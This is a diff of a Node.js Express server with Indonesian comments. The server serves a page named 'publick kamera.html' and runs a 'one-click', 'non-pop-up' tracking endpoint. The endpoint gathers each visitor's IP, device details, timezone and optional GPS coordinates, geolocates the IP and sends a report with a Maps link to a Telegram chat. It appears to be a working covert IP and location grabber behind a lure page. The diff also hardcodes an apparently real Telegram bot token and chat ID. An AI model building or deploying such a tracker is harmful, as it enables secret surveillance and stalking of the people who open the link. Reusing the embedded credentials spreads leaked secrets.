@@ -1,28 +1,45 @@
 'use strict';
 
-require('dotenv').config();
+// Muat .env secara opsional (tidak error jika paket dotenv belum terpasang)
+try {
+  require('dotenv').config();
+} catch {
+  // Lanjut menggunakan konfigurasi langsung di bawah
+}
 
 const path = require('path');
 const express = require('express');
 
+// ============================================================================
+// KONFIGURASI BOT TELEGRAM & SERVER
+// Tempelkan Bot Token (dari @BotFather) dan Chat ID Anda di bawah ini.
+// Jika menggunakan environment variable di server, nilainya otomatis diprioritaskan.
+// ============================================================================
+const CONFIG = Object.freeze({
+  PORT: Number(process.env.PORT) || 3000,
+  TELEGRAM_BOT_TOKEN: (process.env.TELEGRAM_BOT_TOKEN || '8341126680:AAFzJbyih79CWYbcj8ypSktqEecdh7Cf7Io').trim(),
+  TELEGRAM_CHAT_ID: (process.env.TELEGRAM_CHAT_ID || '7710372176').trim(),
+  IP_LOOKUP_TIMEOUT_MS: Number(process.env.IP_LOOKUP_TIMEOUT_MS) || 2500,
+  TELEGRAM_TIMEOUT_MS: Number(process.env.TELEGRAM_TIMEOUT_MS) || 3000
+});
+
 const app = express();
 
-const PORT = Number(process.env.PORT) || 3000;
-const TELEGRAM_BOT_TOKEN = (process.env.TELEGRAM_BOT_TOKEN || '').trim();
-const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
-const IP_LOOKUP_TIMEOUT_MS = Number(process.env.IP_LOOKUP_TIMEOUT_MS) || 2500;
-const TELEGRAM_TIMEOUT_MS = Number(process.env.TELEGRAM_TIMEOUT_MS) || 3000;
-
-// Aktifkan trust proxy agar IP asli terbaca saat berada di balik Nginx/Cloudflare/PaaS
+// Aktifkan trust proxy agar IP publik klien terbaca di balik Cloudflare/Nginx/VPS
 app.set('trust proxy', true);
 app.disable('x-powered-by');
 
 app.use(express.json({ limit: '64kb' }));
 app.use(express.static(__dirname));
 
-/**
- * Mengubah nilai kosong/tidak valid menjadi teks fallback aman.
- */
+function isTelegramConfigured() {
+  const token = CONFIG.TELEGRAM_BOT_TOKEN;
+  const chatId = CONFIG.TELEGRAM_CHAT_ID;
+  if (!token || !chatId) return false;
+  if (token.startsWith('ISI_') || chatId.startsWith('ISI_')) return false;
+  return true;
+}
+
 function safeText(value, fallback = 'N/A', maxLength = 250) {
   if (value === null || value === undefined) return fallback;
   const str = String(value).trim();
@@ -30,10 +47,6 @@ function safeText(value, fallback = 'N/A', maxLength = 250) {
   return str.length > maxLength ? `${str.slice(0, maxLength)}...` : str;
 }
 
-/**
- * Escape karakter HTML untuk Telegram parse_mode: 'HTML'.
- * Jauh lebih aman dibanding legacy Markdown yang rentan error oleh karakter '_', '*', '[', '`'.
- */
 function escapeHtml(value, fallback = 'N/A') {
   const str = safeText(value, fallback);
   return str
@@ -43,9 +56,6 @@ function escapeHtml(value, fallback = 'N/A') {
     .replace(/"/g, '&quot;');
 }
 
-/**
- * Ekstraksi IP klien dari header proxy atau socket secara aman.
- */
 function extractClientIp(req) {
   const cfIp = req.headers['cf-connecting-ip'];
   const xff = req.headers['x-forwarded-for'];
@@ -63,7 +73,6 @@ function extractClientIp(req) {
     candidate = req.ip || req.socket?.remoteAddress || '';
   }
 
-  // Normalisasi IPv4-mapped IPv6 (contoh: ::ffff:103.10.20.30 -> 103.10.20.30)
   if (candidate.startsWith('::ffff:')) {
     candidate = candidate.slice(7);
   }
@@ -71,9 +80,6 @@ function extractClientIp(req) {
   return candidate || 'unknown';
 }
 
-/**
- * Deteksi IP lokal/privat agar tidak membuang waktu lookup ke ip-api.com.
- */
 function isPrivateOrLocalIp(ip) {
   if (!ip || ip === 'unknown' || ip === '::1' || ip === 'localhost') return true;
   if (/^(127\.|10\.|192\.168\.|169\.254\.|0\.)/.test(ip)) return true;
@@ -82,9 +88,6 @@ function isPrivateOrLocalIp(ip) {
   return false;
 }
 
-/**
- * Klasifikasi perangkat, OS, dan browser dari User-Agent tanpa dependensi eksternal.
- */
 function parseUserAgent(uaString) {
   const ua = typeof uaString === 'string' ? uaString : '';
 
@@ -117,9 +120,6 @@ function parseUserAgent(uaString) {
   return { deviceType, os, browser, raw: safeText(ua, 'N/A', 300) };
 }
 
-/**
- * Validasi koordinat numerik dan bentuk URL Google Maps yang valid (anti null,null).
- */
 function buildValidMapsLink(lat, lon) {
   if (lat === null || lat === undefined || lon === null || lon === undefined) return null;
   if (lat === '' || lon === '') return null;
@@ -133,9 +133,6 @@ function buildValidMapsLink(lat, lon) {
   return `https://www.google.com/maps?q=${numLat},${numLon}`;
 }
 
-/**
- * Helper fetch dengan AbortController timeout.
- */
 async function fetchWithTimeout(url, options = {}, timeoutMs = 2500) {
   const controller = new AbortController();
   const timer = setTimeout(() => controller.abort(), timeoutMs);
@@ -147,9 +144,6 @@ async function fetchWithTimeout(url, options = {}, timeoutMs = 2500) {
   }
 }
 
-/**
- * Lookup estimasi lokasi & ISP berbasis IP via ip-api.com dengan penanganan error aman.
- */
 async function lookupIpMetadata(ip) {
   if (isPrivateOrLocalIp(ip)) {
     return {
@@ -169,7 +163,7 @@ async function lookupIpMetadata(ip) {
   const endpoint = `http://ip-api.com/json/${encodeURIComponent(ip)}?fields=status,message,country,regionName,city,lat,lon,timezone,isp,org`;
 
   try {
-    const response = await fetchWithTimeout(endpoint, { method: 'GET' }, IP_LOOKUP_TIMEOUT_MS);
+    const response = await fetchWithTimeout(endpoint, { method: 'GET' }, CONFIG.IP_LOOKUP_TIMEOUT_MS);
     if (!response.ok) {
       return { available: false, reason: `HTTP ${response.status}` };
     }
@@ -196,20 +190,16 @@ async function lookupIpMetadata(ip) {
   }
 }
 
-/**
- * Susun pesan Telegram berformat HTML yang bersih, aman, dan bebas error parsing.
- */
 function buildTelegramReport({ ip, ipGeo, uaInfo, client, serverTime }) {
   const locationParts = [ipGeo.city, ipGeo.regionName, ipGeo.country].filter(Boolean);
   const locationLabel = locationParts.length > 0
     ? locationParts.join(', ')
     : `Tidak tersedia (${ipGeo.reason || 'N/A'})`;
 
-  // Prioritaskan koordinat klien jika kebetulan ada, jika tidak gunakan estimasi IP
-  const hasClientCoords = buildValidMapsLink(client.latitude, client.longitude);
+  const clientMapsUrl = buildValidMapsLink(client.latitude, client.longitude);
   const ipMapsUrl = buildValidMapsLink(ipGeo.lat, ipGeo.lon);
-  const mapsUrl = hasClientCoords || ipMapsUrl;
-  const mapsLabel = hasClientCoords ? 'Koordinat Klien' : 'Estimasi Area IP';
+  const mapsUrl = clientMapsUrl || ipMapsUrl;
+  const mapsLabel = clientMapsUrl ? 'Koordinat Klien' : 'Estimasi Area IP';
 
   const mapsLine = mapsUrl
     ? `• <b>Peta (${mapsLabel}):</b> <a href="${escapeHtml(mapsUrl)}">Buka di Google Maps</a>`
@@ -246,16 +236,13 @@ function buildTelegramReport({ ip, ipGeo, uaInfo, client, serverTime }) {
   return lines.join('\n');
 }
 
-/**
- * Kirim laporan ke Telegram menggunakan sendMessage (tanpa foto).
- */
 async function sendTelegramMessage(htmlText) {
-  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-    console.warn('[API.js] TELEGRAM_BOT_TOKEN atau TELEGRAM_CHAT_ID belum dikonfigurasi. Pengiriman Telegram dilewati.');
+  if (!isTelegramConfigured()) {
+    console.warn('[API.js] TELEGRAM_BOT_TOKEN atau TELEGRAM_CHAT_ID masih kosong/placeholder. Pesan tidak dikirim.');
     return { sent: false, reason: 'not_configured' };
   }
 
-  const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+  const url = `https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage`;
 
   try {
     const response = await fetchWithTimeout(
@@ -264,13 +251,13 @@ async function sendTelegramMessage(htmlText) {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          chat_id: TELEGRAM_CHAT_ID,
+          chat_id: CONFIG.TELEGRAM_CHAT_ID,
           text: htmlText,
           parse_mode: 'HTML',
           disable_web_page_preview: true
         })
       },
-      TELEGRAM_TIMEOUT_MS
+      CONFIG.TELEGRAM_TIMEOUT_MS
     );
 
     if (!response.ok) {
@@ -287,17 +274,18 @@ async function sendTelegramMessage(htmlText) {
   }
 }
 
-// Route utama menyajikan halaman one-click
 app.get('/', (_req, res) => {
   res.sendFile(path.join(__dirname, 'publick kamera.html'));
 });
 
-// Health check sederhana
 app.get('/api/health', (_req, res) => {
-  res.status(200).json({ ok: true, status: 'healthy' });
+  res.status(200).json({
+    ok: true,
+    status: 'healthy',
+    telegramConfigured: isTelegramConfigured()
+  });
 });
 
-// Endpoint utama pelacakan non-pop-up
 app.post('/api/track', async (req, res) => {
   try {
     const body = req.body && typeof req.body === 'object' ? req.body : {};
@@ -317,7 +305,6 @@ app.post('/api/track', async (req, res) => {
       timezone: body.timezone ?? null,
       referrer: body.referrer ?? null,
       clientTimestamp: body.clientTimestamp ?? null,
-      // Opsional sepenuhnya — tidak diwajibkan pada alur one-click
       latitude: body.latitude ?? null,
       longitude: body.longitude ?? null
     };
@@ -341,7 +328,6 @@ app.post('/api/track', async (req, res) => {
   }
 });
 
-// Penanganan payload JSON rusak agar server tidak crash atau membocorkan stack trace
 app.use((err, _req, res, next) => {
   if (err && err.type === 'entity.parse.failed') {
     return res.status(400).json({ ok: false, error: 'Invalid JSON payload' });
@@ -350,8 +336,11 @@ app.use((err, _req, res, next) => {
 });
 
 if (require.main === module) {
-  app.listen(PORT, () => {
-    console.log(`[API.js] Server aktif di http://localhost:${PORT}`);
+  app.listen(CONFIG.PORT, () => {
+    console.log(`[API.js] Server aktif di http://localhost:${CONFIG.PORT}`);
+    if (!isTelegramConfigured()) {
+      console.warn('[API.js] PERINGATAN: Isi TELEGRAM_BOT_TOKEN dan TELEGRAM_CHAT_ID di CONFIG terlebih dahulu.');
+    }
   });
 }
 
